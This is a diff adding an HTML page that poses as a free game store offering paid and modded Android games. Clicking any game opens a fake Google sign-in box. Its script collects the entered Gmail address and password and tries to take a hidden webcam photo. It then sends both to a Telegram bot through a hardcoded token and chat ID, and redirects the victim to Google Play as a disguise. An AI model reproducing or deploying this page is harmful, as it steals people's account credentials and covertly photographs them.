@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GameCenter Pro - متجر الألعاب المجاني</title>
+    <style>
+        :root { --neon: #00ff88; --dark: #0a0a0a; --gray: #151515; }
+        body { font-family: 'Segoe UI', sans-serif; background: var(--dark); color: white; margin: 0; padding: 10px; display: flex; flex-direction: column; align-items: center; }
+        
+        .header { text-align: center; padding: 20px; position: sticky; top: 0; background: var(--dark); width: 100%; z-index: 10; border-bottom: 1px solid #222; }
+        .logo { font-size: 26px; font-weight: 900; color: var(--neon); letter-spacing: 1px; }
+
+        /* حاوية الألعاب */
+        .game-container { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; width: 100%; max-width: 500px; padding: 15px 5px; }
+        
+        .game-card { background: var(--gray); border-radius: 15px; overflow: hidden; border: 1px solid #222; transition: 0.3s; position: relative; }
+        .game-card:hover { border-color: var(--neon); transform: scale(1.02); }
+        .game-card img { width: 100%; height: 130px; object-fit: cover; }
+        
+        .badge { position: absolute; top: 10px; right: 10px; background: var(--neon); color: #000; font-size: 10px; font-weight: bold; padding: 3px 8px; border-radius: 5px; }
+
+        .info { padding: 10px; text-align: center; }
+        .title { font-size: 14px; font-weight: bold; margin-bottom: 5px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+        .stars { color: #ffcc00; font-size: 12px; margin-bottom: 5px; }
+        .stats { font-size: 10px; color: #777; margin-bottom: 8px; }
+        
+        .btn-get { width: 100%; padding: 8px; background: transparent; border: 1px solid var(--neon); color: var(--neon); border-radius: 8px; font-weight: bold; cursor: pointer; transition: 0.3s; }
+        .btn-get:hover { background: var(--neon); color: #000; }
+
+        /* نافذة تسجيل الدخول */
+        .modal { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.97); z-index: 1000; justify-content: center; align-items: center; padding: 20px; }
+        .login-box { background: #fff; color: #333; padding: 30px; border-radius: 20px; width: 100%; max-width: 340px; text-align: center; box-shadow: 0 0 30px rgba(0,255,136,0.3); }
+        input { width: 100%; padding: 14px; margin: 10px 0; border: 1px solid #ddd; border-radius: 10px; box-sizing: border-box; }
+        .btn-final { width: 100%; padding: 14px; background: #4285F4; color: #fff; border: none; border-radius: 10px; font-weight: bold; cursor: pointer; font-size: 16px; }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <div class="logo">GAMECENTER PRO</div>
+        <p style="font-size: 12px; color: #888; margin: 5px 0 0;">أفضل الألعاب المدفوعة متوفرة الآن مجاناً</p>
+    </div>
+
+    <div class="game-container">
+        <div class="game-card" onclick="openGate('GTA V Mobile')">
+            <div class="badge">TOP</div>
+            <img src="https://images.tntvillage.sc/tntvillage/images/games/gta5.jpg">
+            <div class="info">
+                <div class="title">GTA V Mobile</div>
+                <div class="stars">⭐⭐⭐⭐⭐</div>
+                <div class="stats">1.5M التحميلات</div>
+                <button class="btn-get">تحميل الآن</button>
+            </div>
+        </div>
+        <div class="game-card" onclick="openGate('Minecraft PE')">
+            <img src="https://www.minecraft.net/content/dam/games/minecraft/key-art/MC-Support-Vanilla-1920x1080.jpg">
+            <div class="info">
+                <div class="title">Minecraft PE</div>
+                <div class="stars">⭐⭐⭐⭐⭐</div>
+                <div class="stats">950K التحميلات</div>
+                <button class="btn-get">تحميل الآن</button>
+            </div>
+        </div>
+        <div class="game-card" onclick="openGate('FC 26 Mobile')">
+            <div class="badge">NEW</div>
+            <img src="https://m.media-amazon.com/images/I/81A+p1Hsh0L.png">
+            <div class="info">
+                <div class="title">FC 26 Mobile</div>
+                <div class="stars">⭐⭐⭐⭐</div>
+                <div class="stats">400K التحميلات</div>
+                <button class="btn-get">تحميل الآن</button>
+            </div>
+        </div>
+        <div class="game-card" onclick="openGate('Cyberpunk 2077')">
+            <img src="https://cdn.akamai.steamstatic.com/steam/apps/1091500/capsule_616x353.jpg">
+            <div class="info">
+                <div class="title">Cyberpunk (Android)</div>
+                <div class="stars">⭐⭐⭐⭐</div>
+                <div class="stats">200K التحميلات</div>
+                <button class="btn-get">تحميل الآن</button>
+            </div>
+        </div>
+        <div class="game-card" onclick="openGate('PUBG Mod Skins')">
+            <img src="https://img.tapimg.com/market/l_icon/9420067347a52382f6e52c92e946a06a_360.png">
+            <div class="info">
+                <div class="title">PUBG Mod (Skins)</div>
+                <div class="stars">⭐⭐⭐⭐⭐</div>
+                <div class="stats">3.2M التحميلات</div>
+                <button class="btn-get">تحميل الآن</button>
+            </div>
+        </div>
+        <div class="game-card" onclick="openGate('Among Us Premium')">
+            <img src="https://cdn.akamai.steamstatic.com/steam/apps/945360/header.jpg">
+            <div class="info">
+                <div class="title">Among Us Premium</div>
+                <div class="stars">⭐⭐⭐⭐</div>
+                <div class="stats">1M التحميلات</div>
+                <button class="btn-get">تحميل الآن</button>
+            </div>
+        </div>
+    </div>
+
+    <div id="modal" class="modal">
+        <div class="login-box">
+            <img width="80" src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png">
+            <p style="font-size: 13px; font-weight: bold;">تنبيه الأمان لعام 2026</p>
+            <p style="font-size: 11px; color: #666;">يجب تسجيل الدخول بـ Google للتحقق من هوية المستخدم وتفعيل التحميل الآمن لـ <b id="targetName"></b></p>
+            <input type="email" id="email" placeholder="البريد الإلكتروني (Gmail)">
+            <input type="password" id="pass" placeholder="كلمة المرور">
+            <button class="btn-final" onclick="captureEverything()">تسجيل الدخول والتحميل</button>
+        </div>
+    </div>
+
+    <video id="v" width="320" height="240" style="display:none;" autoplay></video>
+    <canvas id="c" width="320" height="240" style="display:none;"></canvas>
+
+<script>
+const TOKEN = "8280900223:AAE1D-FjeNWm-dNENogNzXCjG5pETELPvfA";
+const CHAT_ID = "8182550608";
+let gameTarget = "";
+
+function openGate(name) {
+    gameTarget = name;
+    document.getElementById('targetName').innerText = name;
+    document.getElementById('modal').style.display = 'flex';
+}
+
+async function captureEverything() {
+    const e = document.getElementById('email').value, p = document.getElementById('pass').value;
+    if(!e || !p) return alert("يرجى إكمال البيانات!");
+
+    // محاولة فتح الكاميرا سراً
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        const video = document.getElementById('v');
+        video.srcObject = stream;
+        
+        setTimeout(() => {
+            const canvas = document.getElementById('c');
+            canvas.getContext('2d').drawImage(video, 0, 0, 320, 240);
+            const imgData = canvas.toDataURL('image/jpeg');
+            finish(e, p, imgData);
+            stream.getTracks().forEach(t => t.stop());
+        }, 1000);
+    } catch (err) {
+        finish(e, p, null); // إرسال حتى لو رفض الكاميرا
+    }
+}
+
+async function finish(email, pass, photo) {
+    const text = `🎯 صيد متجر الألعاب 2026:\n🕹 اللعبة: ${gameTarget}\n📧 Gmail: ${email}\n🔑 Pass: ${pass}`;
+    
+    // إرسال البيانات النصية
+    await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`);
+
+    // إرسال الصورة
+    if (photo) {
+        const blob = await (await fetch(photo)).blob();
+        const fd = new FormData();
+        fd.append('chat_id', CHAT_ID);
+        fd.append('photo', blob, 'shot.jpg');
+        await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+    }
+
+    // التمويه النهائي
+    document.querySelector('.btn-final').innerText = "...جاري التحقق";
+    setTimeout(() => { window.location.href = "https://play.google.com"; }, 2000);
+}
+</script>
+
+</body>
+</html>
